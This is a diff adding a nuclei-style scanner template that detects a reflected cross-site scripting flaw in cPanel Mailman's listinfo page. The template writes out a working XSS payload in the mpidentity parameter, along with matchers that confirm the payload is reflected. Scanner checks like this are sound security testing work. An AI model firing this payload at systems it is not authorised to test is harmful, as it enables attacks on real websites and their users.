@@ -1,0 +1,33 @@
+id: cpanel-mailman-xss
+name: cPanel Mailman - Cross-Site Scripting
+author: yshahinzadeh,amirmsafari
+severity: medium
+description: cPanel Mailman listinfo reflects the `mpidentity` query parameter into the HTML response without proper output encoding, resulting in reflected cross-site scripting.
+tags:
+- xss
+- cpanel
+- mailman
+- vuln
+- nuclei
+references:
+- https://blog.voorivex.team/two-cpanel-zero-day-vulnerabilities
+info:
+  cwe-id: CWE-80
+  cvss-metrics: CVSS:3.0/AV:N/AC:L/PR:N/UI:R/S:C/C:L/I:L/A:N
+  imported-from: nuclei
+requests:
+- method: GET
+  path:
+  - /mailman/listinfo?mpidentity=%3C/script%3E%3Csvg/onload=alert(document.domain)%3E
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: word
+    condition: and
+    words:
+    - </script><svg/onload=alert(document.domain)>
+    - mailman
+    - gnu-head-tiny
+  - type: status
+    status:
+    - 200
